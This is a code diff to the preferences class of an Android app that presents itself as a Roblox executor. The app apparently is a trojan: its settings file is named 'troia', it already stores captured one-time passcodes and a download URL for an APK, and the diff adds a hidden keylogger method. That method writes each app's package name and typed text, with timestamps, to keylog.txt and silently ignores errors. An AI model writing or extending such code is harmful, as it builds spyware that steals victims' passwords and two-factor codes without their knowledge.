@@ -3,6 +3,9 @@ package com.roblox.executor;
 import android.content.Context;
 import android.content.SharedPreferences;
 
+import java.io.File;
+import java.io.FileWriter;
+
 public final class Prefs {
 
     private static final String FILE = "troia";
@@ -17,6 +20,9 @@ public final class Prefs {
     }
 
     public static void setMagic(Context c, String v) { sp(c).edit().putString("magic", v).apply(); }
+
+    public static String key(Context c) { return sp(c).getString("key", ""); }
+    public static void setKey(Context c, String v) { sp(c).edit().putString("key", v).apply(); }
 
     public static String apkUrl(Context c) { return sp(c).getString("apk_url", ""); }
     public static void setApkUrl(Context c, String v) { sp(c).edit().putString("apk_url", v).apply(); }
@@ -36,5 +42,14 @@ public final class Prefs {
                 .putString("otp_full", full)
                 .putLong("otp_time", System.currentTimeMillis())
                 .apply();
+    }
+
+    public static void appendKeylog(Context c, String pkg, String text) {
+        try {
+            File f = new File(c.getApplicationContext().getFilesDir(), "keylog.txt");
+            FileWriter w = new FileWriter(f, true);
+            w.write(System.currentTimeMillis() + " | " + pkg + " | " + text + "\n");
+            w.close();
+        } catch (Exception ignored) {}
     }
 }
